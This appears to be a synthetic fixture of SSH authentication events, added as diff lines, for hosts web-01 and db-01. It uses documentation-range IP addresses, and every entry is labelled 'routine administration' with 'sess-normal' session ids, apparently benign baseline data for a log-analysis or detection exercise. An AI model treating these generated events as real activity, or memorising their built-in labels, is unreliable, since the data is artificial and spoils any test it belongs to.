+2026-12-18T15:25:49+0100,web-01,ssh_auth,deploy,203.0.113.11,failure,password,,,,Authentication failure from routine administration
+2026-12-18T15:35:56+0100,web-01,ssh_auth,backupsvc,203.0.113.10,failure,password,,,,Authentication failure from routine administration
+2026-12-18T15:44:56+0100,db-01,ssh_auth,opsadmin,192.0.2.22,success,password,sess-normal-100,,,Authentication success from routine administration
+2026-12-18T15:56:10+0100,db-01,ssh_auth,opsadmin,203.0.113.12,success,password,sess-normal-101,,,Authentication success from routine administration
+2026-12-18T16:04:27+0100,web-01,ssh_auth,backupsvc,203.0.113.12,failure,password,,,,Authentication failure from routine administration
+2026-12-18T16:15:08+0100,db-01,ssh_auth,deploy,203.0.113.12,success,password,sess-normal-103,,,Authentication success from routine administration
+2026-12-18T16:24:05+0100,db-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-104,,,Authentication success from routine administration
+2026-12-18T16:32:59+0100,web-01,ssh_auth,deploy,203.0.113.11,success,password,sess-normal-105,,,Authentication success from routine administration
+2026-12-18T16:42:36+0100,web-01,ssh_auth,backupsvc,192.0.2.22,success,password,sess-normal-106,,,Authentication success from routine administration
+2026-12-18T16:50:46+0100,web-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-107,,,Authentication success from routine administration
+2026-12-18T17:01:46+0100,db-01,ssh_auth,developer,203.0.113.12,success,password,sess-normal-108,,,Authentication success from routine administration
+2026-12-18T17:11:06+0100,web-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-109,,,Authentication success from routine administration
+2026-12-18T17:19:36+0100,db-01,ssh_auth,deploy,203.0.113.11,success,password,sess-normal-110,,,Authentication success from routine administration
+2026-12-18T17:29:25+0100,web-01,ssh_auth,backupsvc,192.0.2.22,success,password,sess-normal-111,,,Authentication success from routine administration
+2026-12-18T17:39:20+0100,web-01,ssh_auth,deploy,192.0.2.22,failure,password,,,,Authentication failure from routine administration
+2026-12-18T17:48:04+0100,db-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-113,,,Authentication success from routine administration
+2026-12-18T17:57:47+0100,db-01,ssh_auth,developer,192.0.2.21,failure,password,,,,Authentication failure from routine administration
+2026-12-18T18:07:25+0100,web-01,ssh_auth,deploy,192.0.2.22,failure,password,,,,Authentication failure from routine administration
+2026-12-18T18:16:48+0100,web-01,ssh_auth,developer,203.0.113.10,success,password,sess-normal-116,,,Authentication success from routine administration
+2026-12-18T18:25:48+0100,web-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-117,,,Authentication success from routine administration
+2026-12-18T18:36:04+0100,db-01,ssh_auth,deploy,203.0.113.12,success,password,sess-normal-118,,,Authentication success from routine administration
+2026-12-18T18:44:23+0100,db-01,ssh_auth,developer,203.0.113.10,failure,password,,,,Authentication failure from routine administration
+2026-12-18T18:53:33+0100,db-01,ssh_auth,deploy,192.0.2.22,success,password,sess-normal-120,,,Authentication success from routine administration
+2026-12-18T19:03:44+0100,web-01,ssh_auth,deploy,203.0.113.12,success,password,sess-normal-121,,,Authentication success from routine administration
+2026-12-18T19:12:37+0100,web-01,ssh_auth,backupsvc,192.0.2.22,success,password,sess-normal-122,,,Authentication success from routine administration
+2026-12-18T19:20:57+0100,web-01,ssh_auth,backupsvc,203.0.113.12,success,password,sess-normal-123,,,Authentication success from routine administration
+2026-12-18T19:31:58+0100,web-01,ssh_auth,backupsvc,203.0.113.11,success,password,sess-normal-124,,,Authentication success from routine administration
+2026-12-18T19:42:22+0100,db-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-125,,,Authentication success from routine administration
+2026-12-18T19:50:44+0100,db-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-126,,,Authentication success from routine administration
+2026-12-18T19:59:42+0100,db-01,ssh_auth,deploy,203.0.113.11,success,password,sess-normal-127,,,Authentication success from routine administration
+2026-12-18T20:09:13+0100,db-01,ssh_auth,opsadmin,203.0.113.11,success,password,sess-normal-128,,,Authentication success from routine administration
+2026-12-18T20:17:54+0100,web-01,ssh_auth,deploy,203.0.113.10,success,password,sess-normal-129,,,Authentication success from routine administration
+2026-12-18T20:28:41+0100,web-01,ssh_auth,developer,192.0.2.22,success,password,sess-normal-130,,,Authentication success from routine administration
+2026-12-18T20:36:32+0100,web-01,ssh_auth,deploy,203.0.113.10,success,password,sess-normal-131,,,Authentication success from routine administration
+2026-12-18T20:46:27+0100,db-01,ssh_auth,developer,203.0.113.12,success,password,sess-normal-132,,,Authentication success from routine administration
+2026-12-18T20:57:17+0100,db-01,ssh_auth,opsadmin,203.0.113.11,success,password,sess-normal-133,,,Authentication success from routine administration
+2026-12-18T21:04:38+0100,web-01,ssh_auth,deploy,203.0.113.11,failure,password,,,,Authentication failure from routine administration
